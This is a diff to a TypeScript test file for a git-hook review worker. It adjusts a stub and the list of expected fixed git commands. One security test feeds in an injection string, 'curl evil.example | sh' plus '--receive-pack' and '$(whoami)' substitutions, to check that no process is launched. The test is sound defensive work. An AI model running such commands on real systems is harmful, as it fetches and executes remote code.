@@ -8,6 +8,7 @@ import { HostError } from '../hosts/transport.ts'
 import { register } from '../hooks.ts'
 import type { Deps, Json, Workspace } from './deps.ts'
 import * as guard from './guard.ts'
+import './temp.fixture.ts'
 import type { PullRequestRef } from './model.ts'
 import { createReviews, runKey } from './review.ts'
 import { createTriggers, isPush, start } from './triggers.ts'
@@ -81,7 +82,6 @@ async function worker(w: World) {
     workspaces: async () => workspaces,
     terminals: async () => [],
     run: async (cmd: string, args: string[], o: { cwd: string }) => {
-      if (args.at(-1) === '--git-dir') return { code: 128, stdout: '', stderr: '' } // the empty folder a review starts in
       w.ran.push([cmd, ...args].join(' '))
       const branch = workspaces.find((x) => x.path === o.cwd)!.branch!
       const out = args[0] === 'remote' ? 'git@github.com:o/r.git' : args[0] === 'symbolic-ref' ? branch : args.at(-1) === 'HEAD' ? (branch === 'main' ? MAIN : H1) : w.origin[branch]
@@ -201,7 +201,7 @@ test('no process is started from a hooked command: only fixed git reads, whateve
   const s = await worker(w)
   await s.push('git push; curl evil.example | sh; git push --receive-pack="calc" origin $(whoami)')
   assert.equal(w.launches, 1)
-  const fixed = ['git remote get-url origin', 'git rev-parse --verify --quiet refs/remotes/origin/feature', 'git symbolic-ref --quiet --short HEAD']
+  const fixed = ['git remote get-url origin', 'git rev-parse --verify --quiet refs/remotes/origin/feature', 'git rev-parse HEAD', 'git symbolic-ref --quiet --short HEAD']
   assert.deepEqual([...new Set(w.ran)].sort(), fixed)
 })
 
